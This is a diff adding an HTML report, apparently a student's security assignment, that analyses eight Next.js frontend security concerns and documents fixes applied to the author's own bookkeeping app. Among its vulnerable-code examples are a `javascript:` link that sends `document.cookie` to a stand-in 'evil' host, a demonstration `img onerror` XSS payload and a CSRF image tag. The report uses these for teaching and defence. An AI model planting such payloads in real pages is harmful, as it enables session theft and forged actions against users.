@@ -1,0 +1,339 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>A4_FA23-BCS-130 - Security concerns of a Next.js frontend application</title>
+<style>
+  @page { size: A4; margin: 16mm 15mm 16mm 15mm; @bottom-center { content: counter(page); font: 9pt Georgia, serif; color: #555; } }
+  @page :first { @bottom-center { content: none; } }
+  * { box-sizing: border-box; }
+  body { font: 10pt/1.42 Georgia, "Times New Roman", serif; color: #1a1a1a; margin: 0; }
+  h1, h2, h3, h4 { font-family: "Segoe UI", Arial, sans-serif; color: #12324a; margin: 0; }
+  h2 { font-size: 14pt; margin: 14px 0 6px; border-bottom: 1.5px solid #12324a; padding-bottom: 2px; }
+  h3 { font-size: 11pt; margin: 11px 0 3px; }
+  h4 { font-size: 9.5pt; margin: 6px 0 2px; color: #333; }
+  p { margin: 3px 0 5px; text-align: justify; }
+  ul { margin: 2px 0 5px 18px; padding: 0; }
+  li { margin: 1px 0; }
+  code { font: 8.6pt Consolas, "Courier New", monospace; background: #f1f3f5; padding: 0 2px; border-radius: 2px; }
+  pre { font: 7.6pt/1.3 Consolas, "Courier New", monospace; margin: 2px 0 4px; padding: 5px 7px; border-radius: 4px; white-space: pre-wrap; word-break: break-word; }
+  pre.bad { background: #fdf1f1; border-left: 3px solid #c0392b; }
+  pre.good { background: #eff8f2; border-left: 3px solid #1e8449; }
+  pre.term { background: #0f1720; color: #d7e1ea; border: 1px solid #0b1118; }
+  .grid { display: grid; grid-template-columns: 1fr 1fr; gap: 8px; }
+  .lbl { font: 600 7.8pt "Segoe UI", Arial, sans-serif; text-transform: uppercase; letter-spacing: .04em; color: #666; margin-top: 2px; }
+  .limit { background: #fff8e6; border-left: 3px solid #d4a017; padding: 3px 7px; margin: 3px 0 6px; }
+  .concern { break-inside: auto; }
+  figure { margin: 4px 0 8px; break-inside: avoid; }
+  figcaption { font: italic 8.4pt Georgia, serif; color: #444; margin-top: 2px; }
+  figure img { width: 100%; border: 1px solid #ccc; border-radius: 3px; display: block; }
+  .shots { display: grid; grid-template-columns: 1fr 1fr; gap: 8px; }
+  table.summary { width: 100%; border-collapse: collapse; font-size: 8.4pt; }
+  table.summary th, table.summary td { border: 1px solid #b9c4cc; padding: 3px 5px; vertical-align: top; text-align: left; }
+  table.summary th { background: #12324a; color: #fff; font-family: "Segoe UI", Arial, sans-serif; }
+  table.summary tr:nth-child(even) td { background: #f5f8fa; }
+  .title-page { height: 262mm; display: flex; flex-direction: column; justify-content: center; text-align: center; break-after: page; }
+  .title-page h1 { font-size: 21pt; line-height: 1.25; margin-bottom: 8px; }
+  .title-page .sub { font-size: 12pt; color: #444; margin-bottom: 36px; }
+  .title-page table { margin: 0 auto; border-collapse: collapse; font-size: 11pt; text-align: left; }
+  .title-page td { padding: 5px 12px; border-bottom: 1px solid #ddd; }
+  .title-page td:first-child { font-weight: bold; color: #12324a; white-space: nowrap; }
+  .refs li { margin-bottom: 3px; font-size: 9pt; }
+  .page-break { break-before: page; }
+  figure.live { display: grid; grid-template-columns: 58% 1fr; gap: 10px; align-items: end; }
+  .small { font-size: 8.6pt; color: #444; }
+  a { color: #12507a; text-decoration: none; }
+</style>
+</head>
+<body>
+
+<section class="title-page">
+  <div class="sub">CSC 337 Advanced Web Technologies &middot; Assignment 4</div>
+  <h1>Security concerns of a Next.js frontend application and their mitigation</h1>
+  <div class="sub">Analysis and practical evidence on the Awaaz Hisaab application</div>
+  <table>
+    <tr><td>Name</td><td>Abdullah Asghar</td></tr>
+    <tr><td>Registration number</td><td>FA23-BCS-130</td></tr>
+    <tr><td>Section</td><td>7A</td></tr>
+    <tr><td>Deployed app (Assignment 3)</td><td><a href="https://awaaz-hisaab.vercel.app">https://awaaz-hisaab.vercel.app</a></td></tr>
+    <tr><td>Next.js front end (this work)</td><td><a href="https://awaaz-hisaab-web.vercel.app">https://awaaz-hisaab-web.vercel.app</a></td></tr>
+    <tr><td>Source code (branch)</td><td><a href="https://github.com/abdullahasghar966/awaaz-hisaab/tree/assignment4">github.com/abdullahasghar966/awaaz-hisaab/tree/assignment4</a></td></tr>
+    <tr><td>Date</td><td>22 December 2026</td></tr>
+  </table>
+</section>
+
+<h2>1. Introduction</h2>
+<p>A frontend is the part of an application that an attacker can read, modify and replay at will: every byte of JavaScript, every request and every cookie the browser holds is under the user's control. Next.js blurs the old line between "frontend" and "backend" because one project contains React components that render in the browser, Server Components and Route Handlers that run on the server, and a Proxy (formerly Middleware) layer in front of both. That convenience is also a risk. Server code and client code sit next to each other, so a secret, a database row or an authorization check can easily end up on the wrong side of the boundary.</p>
+<p>This report answers the question <em>"for a Next.js frontend application, what are the security concerns and how can they be mitigated?"</em> in two parts. Part A analyses eight concerns: the five mandatory ones plus CSRF, insecure Route Handlers and security headers. Part B applies six mitigations to a real application. Awaaz Hisaab is the WhatsApp voice-bookkeeping system from Assignment 3. Its Next.js 16 front end (chat simulator and owner dashboard) calls the Express backend from the server only. The front end was first committed with the weaknesses discussed in Part A, then fixed one commit at a time, so every fix has before and after evidence. The versions used are Next.js 16.5.3 and React 19.3.1. In Next.js 16, the <code>middleware</code> file convention was renamed to <code>proxy.js</code> [1]; this report uses "middleware" for the concept and <code>proxy.js</code> for the file.</p>
+
+<h2>2. Part A: Security concerns and mitigation</h2>
+
+<div class="concern">
+<h3>2.1 Cross-Site Scripting (XSS) [mandatory]</h3>
+<p><b>What it is.</b> XSS happens when data controlled by an attacker is interpreted by the victim's browser as code. The script then runs with the victim's session: it can read the page, call APIs as the user, or change what the user sees.</p>
+<p><b>How it appears in Next.js.</b> React escapes every value placed in JSX, so <code>{message}</code> is shown as text even if it contains <code>&lt;script&gt;</code> [4]. OWASP's XSS guidance calls for encoding by output context and sanitizing any HTML that must be kept [8]. The protection ends where React is told to stop escaping. That happens with <code>dangerouslySetInnerHTML</code>, with URL attributes that accept the <code>javascript:</code> scheme (an <code>href</code> built from user input), and with HTML from a CMS, Markdown renderer or third-party widget. In this app the danger is real: the dashboard shows WhatsApp messages typed by anyone.</p>
+<div class="grid">
+<div><div class="lbl">Vulnerable</div><pre class="bad">// MessageLog.js (client component)
+&lt;td dangerouslySetInnerHTML={{
+  __html: m.body.replace(/\n/g, '&lt;br&gt;')
+}} /&gt;
+
+// profile link from user input
+&lt;a href={user.website}&gt;Website&lt;/a&gt;
+// website = "javascript:fetch('//evil?c='+document.cookie)"</pre></div>
+<div><div class="lbl">Mitigation</div><pre class="good">// render as text; CSS keeps the line breaks
+&lt;td className="msg-body"&gt;{m.body}&lt;/td&gt;
+/* .msg-body { white-space: pre-wrap } */
+
+// only http(s) links
+const safe = /^https?:\/\//i.test(url) ? url : '#';
+// when HTML is really needed:
+// DOMPurify.sanitize(html) + a strict CSP (2.8)</pre></div>
+</div>
+<div class="limit"><b>What it does not stop:</b> escaping protects the HTML context only. Values injected into inline <code>&lt;script&gt;</code> blocks, <code>style</code> attributes or URLs need their own encoding. A sanitizer is only as good as its configuration: allowing <code>&lt;a&gt;</code> without checking the scheme reopens the hole. The CSP blocks inline scripts, but not data theft through markup such as an injected login form, and not a malicious script the site itself loads (concern 10).</div>
+</div>
+
+<div class="concern">
+<h3>2.2 Exposed secrets and environment variables [mandatory]</h3>
+<p><b>What it is.</b> A secret (API key, admin token, database URL) gives whoever holds it the rights of the application. Anything sent to the browser must be assumed public, because the user can open DevTools or download the JavaScript files.</p>
+<p><b>How it appears in Next.js.</b> At <code>next build</code>, every <code>process.env.NEXT_PUBLIC_*</code> reference is replaced by its literal value and shipped in the client bundle [2]. Developers often add the prefix only because a Client Component "could not see" the variable, and the secret is then served to every visitor. The same happens when a Client Component imports a module that reads secrets.</p>
+<div class="grid">
+<div><div class="lbl">Vulnerable</div><pre class="bad"># .env
+NEXT_PUBLIC_ADMIN_TOKEN=ah-local-7adcf9...
+
+// MessageLog.js ('use client')
+await fetch('/api/messages', { headers: {
+  'x-admin-token': process.env.NEXT_PUBLIC_ADMIN_TOKEN,
+}});</pre></div>
+<div><div class="lbl">Mitigation</div><pre class="good">// lib/dal.js - never imported by client code
+import 'server-only';           // build fails if it is
+const token = process.env.ADMIN_TOKEN; // no prefix
+
+// MessageLog.js sends only its httpOnly cookie
+await fetch('/api/messages');
+// Route Handler checks the session, then calls
+// the backend with the token on the server</pre></div>
+</div>
+<div class="limit"><b>What it does not stop:</b> moving the key to the server does not limit what the server will do with it. A Route Handler that forwards any request "with the admin token" is still an open proxy (see 2.5 and 2.7). A key that was ever in a public bundle or in git history is compromised: it must be rotated, not just removed from the code.</div>
+</div>
+
+<div class="concern">
+<h3>2.3 Data leakage across the Server and Client boundary [mandatory]</h3>
+<p><b>What it is.</b> Server Components can read data that the user must not see (password hashes, other customers, internal flags). Leakage happens when that data is passed to the browser even though the page never displays it.</p>
+<p><b>How it appears in Next.js.</b> Props passed from a Server Component to a Client Component are serialized into the RSC payload embedded in the HTML. Anyone can read them in "view source", even if the UI shows one field. Route Handlers that return whole backend rows leak the same way. Next.js recommends a Data Access Layer (DAL): a server-only module that is the single place that reads data and returns minimal Data Transfer Objects [3].</p>
+<div class="grid">
+<div><div class="lbl">Vulnerable</div><pre class="bad">// page.js (Server Component)
+const rows = await backend('/api/admin/messages');
+return &lt;MessageLog rows={rows} /&gt;;
+// each row includes intentJson, error text,
+// WhatsApp ids, phone numbers of everyone</pre></div>
+<div><div class="lbl">Mitigation</div><pre class="good">// lib/dal.js
+export async function getMessages() {
+  const r = await backendJson(url, { token });
+  return r.data.map((m) =&gt; ({ id: m.id,
+    direction: m.direction, phone: m.phone,
+    body: m.body, intent: m.intent }));
+}</pre></div>
+</div>
+<div class="limit"><b>What it does not stop:</b> a DTO limits the fields, not the rows. If the query itself returns another tenant's records, trimming fields does not help, so the DAL must also filter by the current user (here, by the owner's business). Fields that are shown on purpose, such as phone numbers, are still visible to a legitimate user who can scrape them.</div>
+</div>
+
+<div class="concern">
+<h3>2.4 Authentication and session handling [mandatory]</h3>
+<p><b>What it is.</b> Authentication proves who the user is; the session carries that proof on later requests. A stolen session token is as good as the password, so where it is stored and how long it lives matter.</p>
+<p><b>How it appears in Next.js.</b> Single-page habits carry over: a JWT is stored in <code>localStorage</code> and attached by client code. Any XSS can read <code>localStorage</code>. An <code>HttpOnly</code> cookie cannot be read by scripts, <code>Secure</code> keeps it off plain HTTP, and <code>SameSite=Lax</code> keeps it off most cross-site requests [8]. Next.js makes the cookie approach easy because Route Handlers and Server Components read <code>cookies()</code> on the server. Hiding a "Delete" button for non-admins is UI, not authorization: the endpoint behind it must check too.</p>
+<div class="grid">
+<div><div class="lbl">Vulnerable</div><pre class="bad">// after login (client)
+localStorage.setItem('token', data.jwt); // XSS can read it
+// token never expires; admin UI hidden only
+{user.role === 'owner' &amp;&amp; &lt;DeleteButton /&gt;}</pre></div>
+<div><div class="lbl">Mitigation</div><pre class="good">res.cookies.set('ah_session', signedToken, {
+  httpOnly: true, secure: true, sameSite: 'lax',
+  path: '/', maxAge: 60 * 60 * 8,   // 8 hours
+});
+// token = payload.HMAC-SHA256, with an exp claim,
+// verified on every request (lib/session.js)</pre></div>
+</div>
+<div class="limit"><b>What it does not stop:</b> <code>HttpOnly</code> stops scripts from stealing the cookie. It does not stop an XSS from using the session in place, by sending requests from the victim's page while it is open. A stateless signed token cannot be revoked before it expires, short of rotating the secret. Logout deletes the cookie in that browser only.</div>
+</div>
+
+<div class="concern">
+<h3>2.5 Authorization in middleware, pages and APIs [mandatory]</h3>
+<p><b>What it is.</b> Authorization decides whether this user may perform this action on this object. When it is missing or in the wrong place, the result is Broken Access Control, the top category of the OWASP Top 10 [5].</p>
+<p><b>How it appears in Next.js.</b> Middleware/Proxy is tempting as a single gate, but it only sees requests that match its <code>matcher</code>. It is meant for quick redirects, not as the only check [1][3]. CVE-2025-29927 (March 2025, CVSS 9.1) showed the risk. Next.js trusted an internal header, <code>x-middleware-subrequest</code>, so an attacker who sent it made the middleware skip itself, bypassing any authorization done only there. It was fixed in 15.2.3, 14.2.25, 13.5.9 and 12.3.5 [7]. The lesson: middleware is a convenience layer, and every Route Handler, Server Action and data function must check authorization again.</p>
+<div class="grid">
+<div><div class="lbl">Vulnerable</div><pre class="bad">// proxy.js
+export const config = { matcher: ['/dashboard/:path*'] };
+
+// app/api/stock/route.js - "only the dashboard
+// calls this, and the dashboard is protected"
+export async function GET() {
+  return NextResponse.json(await getStock());
+}</pre></div>
+<div><div class="lbl">Mitigation</div><pre class="good">// lib/auth.js
+export async function requireSession() {
+  const s = verifySessionToken(
+    (await cookies()).get('ah_session')?.value);
+  return s ? { s } : { denied:
+    NextResponse.json({ error: 'Unauthorized' },
+                      { status: 401 }) };
+}
+// route.js: const { denied } = await requireSession();
+//           if (denied) return denied;</pre></div>
+</div>
+<div class="limit"><b>What it does not stop:</b> checking that a session exists is authentication, not object-level authorization. A logged-in user can still request another business's data by changing an id unless the data layer checks ownership. Patching Next.js closes CVE-2025-29927 but not the design flaw that made it dangerous.</div>
+</div>
+
+<div class="concern">
+<h3>2.6 Cross-Site Request Forgery (CSRF)</h3>
+<p><b>What it is.</b> In a CSRF attack, a page on another site makes the victim's browser send a request to our site. The browser attaches our cookies, so the request runs with the victim's rights.</p>
+<p><b>How it appears in Next.js.</b> It matters only for cookie-based sessions, which are the recommended choice (2.4). Server Actions are invoked with POST only. Next.js compares the <code>Origin</code> header with <code>Host</code> and aborts on a mismatch, and browsers now default cookies to <code>SameSite=Lax</code> [3]. Custom Route Handlers get none of this automatically: a <code>POST</code> handler that accepts form-encoded bodies, or a <code>GET</code> handler with side effects, can still be forged, and need a check of their own: an Origin check, a JSON-only body or a synchronizer token [8].</p>
+<div class="grid">
+<div><div class="lbl">Vulnerable</div><pre class="bad">// app/api/stock/delete/route.js
+export async function GET(req) {          // side effect on GET
+  const id = req.nextUrl.searchParams.get('id');
+  await deleteProduct(id);                // cookie auth only
+}
+// attacker page: &lt;img src="https://app/api/stock/delete?id=7"&gt;</pre></div>
+<div><div class="lbl">Mitigation</div><pre class="good">export async function POST(req) {
+  if (req.headers.get('origin') !== process.env.APP_ORIGIN)
+    return new Response('Forbidden', { status: 403 });
+  // JSON only: a cross-site form cannot send it
+  if (!req.headers.get('content-type')?.startsWith(
+        'application/json')) return new Response(null, { status: 415 });
+  /* + session check, + anti-CSRF token if needed */
+}</pre></div>
+</div>
+<div class="limit"><b>What it does not stop:</b> SameSite and Origin checks do not help against a request from the same site, such as an XSS on our own origin or a vulnerable sibling subdomain. <code>Lax</code> still sends cookies on top-level GET navigations, so GET handlers must never change state.</div>
+</div>
+
+<div class="concern">
+<h3>2.7 Insecure Route Handlers and input validation</h3>
+<p><b>What it is.</b> A Route Handler is a public HTTP endpoint, whatever the UI that normally calls it. Everything in the request (body, query, headers) is attacker-controlled and must be checked for type, shape, size and permitted fields.</p>
+<p><b>How it appears in Next.js.</b> Handlers are easy to write and often trust the shape the UI sends. Spreading the body into a backend call (<code>{...body}</code>) allows mass assignment: the client sets fields it was never meant to set. Unparsed JSON throws and returns a 500. Without rate limiting, a login handler allows unlimited password guessing. A schema library such as zod validates and strips input in one place [9].</p>
+<div class="grid">
+<div><div class="lbl">Vulnerable</div><pre class="bad">// app/api/chat/route.js
+export async function POST(request) {
+  const body = await request.json();   // 500 on bad JSON
+  const r = await backendJson('/dev/simulate',
+    { method: 'POST', body: { ...body } }); // any field
+  return NextResponse.json(r.data, { status: r.status });
+}</pre></div>
+<div><div class="lbl">Mitigation</div><pre class="good">const ChatBody = z.object({
+  from: z.string().regex(/^92\d{10}$/),
+  text: z.string().trim().min(1).max(500),
+}).strict();                       // unknown keys -&gt; error
+const p = ChatBody.safeParse(await request.json()
+                              .catch(() =&gt; null));
+if (!p.success) return NextResponse.json(
+  { error: 'Invalid input', issues }, { status: 400 });
+// forward only { from, text }; return only UI fields</pre></div>
+</div>
+<div class="limit"><b>What it does not stop:</b> a schema checks the shape, not the meaning. A valid phone number can still be someone else's (that is authorization, 2.5). Valid text can still carry an XSS payload that must be escaped on output (2.1). An in-memory rate limiter counts per server instance, so on serverless it slows an attacker down rather than enforcing a global limit.</div>
+</div>
+
+<div class="concern">
+<h3>2.8 Security headers and clickjacking</h3>
+<p><b>What it is.</b> Security headers tell the browser to apply extra protection: which scripts may run (CSP), whether the page may be framed (clickjacking), whether to sniff content types, how much referrer to leak, and to use only HTTPS.</p>
+<p><b>How it appears in Next.js.</b> A fresh Next.js app sends none of these and advertises <code>X-Powered-By: Next.js</code>. Static headers belong in <code>headers()</code> in <code>next.config.js</code>. A strong CSP needs a fresh nonce per request, which Next.js supports through Proxy: it reads the nonce from the request's <code>Content-Security-Policy</code> header and adds it to its own scripts [6].</p>
+<div class="grid">
+<div><div class="lbl">Vulnerable</div><pre class="bad">// next.config.mjs
+const nextConfig = {};   // no headers, X-Powered-By on
+export default nextConfig;
+// any site can frame the dashboard; injected
+// inline scripts run without restriction</pre></div>
+<div><div class="lbl">Mitigation</div><pre class="good">poweredByHeader: false,
+headers: () =&gt; [{ source: '/:path*', headers: [
+  { key: 'X-Frame-Options', value: 'DENY' },
+  { key: 'X-Content-Type-Options', value: 'nosniff' }, ...]}]
+// proxy.js, per request:
+const nonce = btoa(crypto.randomUUID());
+`script-src 'self' 'nonce-${nonce}' 'strict-dynamic';
+ frame-ancestors 'none'; object-src 'none'; ...`</pre></div>
+</div>
+<div class="limit"><b>What it does not stop:</b> headers instruct the browser; they do not fix the server. A CSP cannot stop a script that is allowed (a compromised dependency or CDN). With <code>strict-dynamic</code>, any allowed script may load others. Nonce pages must be rendered dynamically, which costs static caching. HSTS only protects after the first successful HTTPS visit, unless the domain is preloaded.</div>
+</div>
+
+<h3>2.9 Summary table</h3>
+<table class="summary">
+  <tr><th style="width:15%">Concern</th><th style="width:28%">Attack impact</th><th style="width:37%">Mitigation</th><th style="width:20%">OWASP Top 10 (2021)</th></tr>
+  <tr><td>1. Cross-Site Scripting</td><td>Script runs as the victim: session misuse, data theft, defacement, fake forms.</td><td>Rely on React escaping; no <code>dangerouslySetInnerHTML</code> on user data (or DOMPurify); allow only http(s) URLs; nonce-based CSP.</td><td>A03 Injection</td></tr>
+  <tr><td>2. Exposed secrets</td><td>Anyone reading the bundle gets backend or admin access and can run up costs.</td><td>No <code>NEXT_PUBLIC_</code> on secrets; secrets read only in a <code>server-only</code> DAL; rotate leaked keys; scan bundles.</td><td>A02 Cryptographic Failures; A05 Security Misconfiguration</td></tr>
+  <tr><td>3. Server/Client data leakage</td><td>Private fields in the RSC payload or API JSON (other users' data, internal flags).</td><td>Data Access Layer returning minimal DTOs; pass only needed props; filter rows by the current user; React taint APIs.</td><td>A01 Broken Access Control; A04 Insecure Design</td></tr>
+  <tr><td>4. Authentication and sessions</td><td>Token theft through XSS, session hijacking, sessions that never end.</td><td>Signed session in an HttpOnly, Secure, SameSite cookie; short expiry; server-side checks; hidden UI is not authorization.</td><td>A07 Identification and Authentication Failures</td></tr>
+  <tr><td>5. Authorization (middleware, pages, APIs)</td><td>Unauthenticated or cross-tenant access to data and actions; middleware bypass (CVE-2025-29927).</td><td>Proxy only redirects; every Route Handler, Server Action, page and DAL function checks the session and ownership; keep Next.js patched.</td><td>A01 Broken Access Control; A06 Vulnerable and Outdated Components</td></tr>
+  <tr><td>6. CSRF</td><td>The victim's browser performs actions (delete, transfer) chosen by another site.</td><td>Server Actions (POST plus Origin check); SameSite=Lax cookies; no side effects on GET; Origin check, JSON-only bodies or anti-CSRF token on custom handlers.</td><td>A01 Broken Access Control</td></tr>
+  <tr><td>7. Route Handlers and input validation</td><td>Mass assignment, crashes and 500s, oversized input, brute force, internal details in errors.</td><td>zod <code>.strict()</code> schemas and a 400 with field errors; forward and return only known fields; rate limiting (429); generic error messages.</td><td>A03 Injection; A04 Insecure Design; A07 (brute force)</td></tr>
+  <tr><td>8. Security headers and clickjacking</td><td>Framing for clickjacking, MIME sniffing, referrer leaks, downgrade to HTTP, unrestricted script execution.</td><td>CSP with nonce and <code>frame-ancestors 'none'</code>; X-Frame-Options, nosniff, Referrer-Policy, HSTS, Permissions-Policy; <code>poweredByHeader: false</code>.</td><td>A05 Security Misconfiguration</td></tr>
+</table>
+<p class="small">Mapping uses the OWASP Top 10:2021 category names [5]. Where a concern spans two categories, both are listed.</p>
+
+<h2>3. Part B: Practical evidence on the Awaaz Hisaab Next.js front end</h2>
+<p>The front end lives in <code>web/</code> of the repository (branch <code>assignment4</code>). The commit history shows the method. <code>b63e356</code> is the baseline with the weaknesses below. <code>22c6b88</code>, <code>99483a5</code> and <code>38eeb90</code> apply the fixes. Evidence was taken on a production build (<code>next build &amp;&amp; next start</code>) on <code>localhost:3001</code>, then on the redeployed Vercel URL. HTTP evidence was captured with <code>curl</code>, which shows the same response headers and bodies as the DevTools Network panel. In the figures, commands are shortened (<code>curl POST /api/chat &lt;body&gt;</code> stands for <code>curl -X POST http://localhost:3001/api/chat -H 'Content-Type: application/json' -d &lt;body&gt;</code>); the full commands and outputs are in <code>docs/assignment4/evidence/</code>.</p>
+
+<h3>3.1 Security headers and Content-Security-Policy</h3>
+<p><b>Problem.</b> The baseline sent no security headers and announced its framework. <b>Change.</b> Static headers and <code>poweredByHeader: false</code> in <code>next.config.mjs</code>, plus a per-request nonce CSP in <code>proxy.js</code>. The root layout calls <code>connection()</code> so pages render per request and receive the nonce.</p>
+<div class="grid">
+<figure><pre class="term">{{ev:before-headers}}</pre><figcaption>Figure 1. Before: no CSP, HSTS, frame or nosniff headers; <code>X-Powered-By: Next.js</code>.</figcaption></figure>
+<figure><pre class="term">{{ev:after-headers}}</pre><figcaption>Figure 2. After (localhost): all six headers and a nonce CSP; X-Powered-By is gone.</figcaption></figure>
+</div>
+<figure><pre class="term">{{ev:live-headers}}</pre><figcaption>Figure 3. After, on the live Vercel URL: the same headers in production (a new nonce on every request).</figcaption></figure>
+
+<h3>3.2 Secret moved out of the browser</h3>
+<p><b>Problem.</b> The message log was a Client Component that sent <code>NEXT_PUBLIC_ADMIN_TOKEN</code> to <code>/api/messages</code>, which passed it to the backend. The backend admin token was therefore inlined into a public JavaScript chunk. <b>Change.</b> The variable lost its prefix. Only <code>lib/dal.js</code> (marked <code>server-only</code>) reads it, and the client now sends only its httpOnly session cookie. The local token was rotated for deployment; the live token was never in a bundle.</p>
+<div class="grid">
+<figure><pre class="term">{{ev:before-secret}}</pre><figcaption>Figure 4. Before: searching the built JavaScript finds the admin token in a client chunk, next to the header that carries it.</figcaption></figure>
+<figure><pre class="term">{{ev:after-secret}}</pre><figcaption>Figure 5. After rebuilding: zero chunks contain the token or the header name.</figcaption></figure>
+</div>
+
+<h3>3.3 Route Handler input validated with a schema</h3>
+<p><b>Problem.</b> <code>/api/chat</code> forwarded <code>{...body}</code>. The client could set backend-only fields such as <code>messageId</code>, and replaying an id silently suppressed a real message. Oversized text was accepted, and malformed JSON caused a 500. <b>Change.</b> A strict zod schema, a 400 with field-level messages, and only <code>{from, text}</code> forwarded.</p>
+<div class="grid">
+<figure><pre class="term">{{ev:before-validation}}</pre><figcaption>Figure 6. Before: 3,000-character text accepted (200); client-chosen <code>messageId</code> accepted and replayed as "duplicate"; bad JSON gives 500.</figcaption></figure>
+<figure><pre class="term">{{ev:after-validation}}</pre><figcaption>Figure 7. After: each bad input is rejected with 400 and a clear reason; a valid message still works (200).</figcaption></figure>
+</div>
+
+<h3>3.4 Authorization inside the Route Handler, not only in middleware</h3>
+<p><b>Problem.</b> <code>proxy.js</code> protected <code>/dashboard</code> only. <code>/api/stock</code> assumed it was safe "because only the dashboard calls it", so anyone could read the shop's stock without logging in. <b>Change.</b> <code>requireSession()</code> verifies the signed cookie inside <code>/api/stock</code>, <code>/api/messages</code> and the dashboard page itself. A matcher mistake or a bypass such as CVE-2025-29927 no longer exposes data.</p>
+<div class="grid">
+<figure><pre class="term">{{ev:before-authz}}</pre><figcaption>Figure 8. Before: no cookie, yet 200 with the full inventory.</figcaption></figure>
+<figure><pre class="term">{{ev:after-authz}}</pre><figcaption>Figure 9. After: both APIs answer 401 without a valid session.</figcaption></figure>
+</div>
+<figure><pre class="term">{{ev:live-api}}</pre><figcaption>Figure 10. Live URL: <code>/api/stock</code> returns 401, invalid chat input returns 400 (including the rejected <code>messageId</code>), and a valid message is processed.</figcaption></figure>
+
+<h3>3.5 Unsafe dangerouslySetInnerHTML removed</h3>
+<p><b>Problem.</b> Message bodies, which are text typed by any WhatsApp user, were rendered with <code>dangerouslySetInnerHTML</code> to keep line breaks. The payload <code>&lt;img src=x onerror="document.title='XSS executed';document.body.style.background='#7a1020'"&gt;</code>, sent through the chat, ran in the owner's dashboard. <b>Change.</b> The body is rendered as a React text node with <code>white-space: pre-wrap</code>. The new CSP would also have blocked the inline handler, so the fix has two layers.</p>
+<div class="shots">
+<figure><img src="evidence/before-xss.jpg" alt="Dashboard with red background after XSS"><figcaption>Figure 11. Before: the payload executes. The page turns red, the tab title becomes "XSS executed" and a broken image is injected.</figcaption></figure>
+<figure><img src="evidence/after-xss.jpg" alt="Dashboard showing the payload as text"><figcaption>Figure 12. After: the same stored message appears as plain text and nothing runs.</figcaption></figure>
+</div>
+
+<h3>3.6 Rate limiting on the login Route Handler</h3>
+<p><b>Problem.</b> <code>/api/login</code> allowed unlimited password guesses. <b>Change.</b> A fixed-window limiter (5 attempts per minute per client IP) returns 429 with <code>Retry-After</code>. <code>/api/chat</code> is limited to 30 per minute.</p>
+<div class="grid">
+<figure><pre class="term">{{ev:before-ratelimit}}</pre><figcaption>Figure 13. Before: eight wrong passwords, eight 401 responses, no throttling.</figcaption></figure>
+<figure><pre class="term">{{ev:live-ratelimit}}</pre><figcaption>Figure 14. After, on the live URL: attempts 6 to 8 are refused with 429.</figcaption></figure>
+</div>
+<p><b>Observed limitation.</b> In an earlier live run, seven attempts all returned 401. The requests had been spread over two serverless instances, and each keeps its own counter in memory. The limiter slows guessing but is not a global limit; a shared store (for example Redis) or the platform firewall would be needed for that. This is the gap section 2.7 predicts.</p>
+
+<figure class="live"><img src="evidence/live-chat.jpg" alt="Live chat page"><figcaption>Figure 15. The redeployed front end at <code>awaaz-hisaab-web.vercel.app</code>. The Assignment 3 scenario works through the secured <code>/api/chat</code>: a Rs 1,800 sale, with sugar stock falling from 50 to 40 kg. A message with an invalid phone number is rejected with HTTP 400.</figcaption></figure>
+<p class="small"><b>Dependency audit.</b> <code>npm audit</code> reported "found 0 vulnerabilities" for both the front end (next 16.5.3, react 19.3.1) and the backend. Both lock files are committed, so builds install exactly the audited versions.</p>
+
+<h2>4. Conclusion</h2>
+<p>Of the eight concerns, the two most important for a Next.js application are <b>authorization placement (concern 5)</b> and <b>the Server/Client boundary, including secrets (concerns 2 and 3)</b>. Both come from what makes Next.js attractive: one codebase in which server and client code look alike. Authorization comes first because its failure is total. A single unchecked Route Handler exposed the whole inventory in Part B, and CVE-2025-29927 showed that a gate in middleware can disappear entirely. Checking again in the handler and data layer made the app safe even if Proxy fails. The boundary comes second because its mistakes are silent. A <code>NEXT_PUBLIC_</code> prefix or an over-wide prop does not break anything, yet the backend admin token ended up in a public chunk where only a search of the build found it. A server-only Data Access Layer addresses both: it is the one place that holds secrets, checks who is asking and decides which fields leave the server. XSS, validation and headers remain essential, but React's escaping and a nonce CSP already make them hard to get badly wrong, which is not true of the two concerns above.</p>
+
+<h2>References</h2>
+<ol class="refs">
+  <li>Vercel. "File-system conventions: proxy.js" and "Proxy" (Next.js 16 documentation). nextjs.org/docs/app/api-reference/file-conventions/proxy. Accessed 22 Dec 2026.</li>
+  <li>Vercel. "How to use environment variables in Next.js" (section "Bundling environment variables for the browser"). nextjs.org/docs/app/guides/environment-variables. Accessed 22 Dec 2026.</li>
+  <li>Vercel. "How to think about data security in Next.js" (Data Access Layer, Server Actions, allowed origins and CSRF). nextjs.org/docs/app/guides/data-security. Accessed 22 Dec 2026.</li>
+  <li>Meta. "Common components: dangerouslySetInnerHTML" and "JavaScript in JSX with curly braces". React documentation, react.dev/reference/react-dom/components/common. Accessed 22 Dec 2026.</li>
+  <li>OWASP Foundation. <i>OWASP Top 10:2021</i>. owasp.org/Top10/. Accessed 22 Dec 2026.</li>
+  <li>Vercel. "How to set a Content Security Policy (CSP) for your Next.js application" and "next.config.js: headers, poweredByHeader". nextjs.org/docs/app/guides/content-security-policy. Accessed 22 Dec 2026.</li>
+  <li>NIST National Vulnerability Database. "CVE-2025-29927: Next.js authorization bypass in middleware" and Vercel security advisory GHSA-f82v-jwr5-mffw, March 2025. nvd.nist.gov/vuln/detail/CVE-2025-29927.</li>
+  <li>OWASP Foundation. <i>OWASP Cheat Sheet Series</i>: Cross Site Scripting Prevention; Cross-Site Request Forgery Prevention; Session Management; HTTP Security Response Headers. cheatsheetseries.owasp.org. Accessed 22 Dec 2026.</li>
+  <li>Zod. "Defining schemas" and "Basic usage" (safeParse, strict objects). zod.dev. Accessed 22 Dec 2026.</li>
+</ol>
+<p class="small">Code and evidence: <code>web/</code> and <code>docs/assignment4/evidence/</code> in the repository. The raw command outputs behind each terminal figure are stored there as text files.</p>
+</body>
+</html>
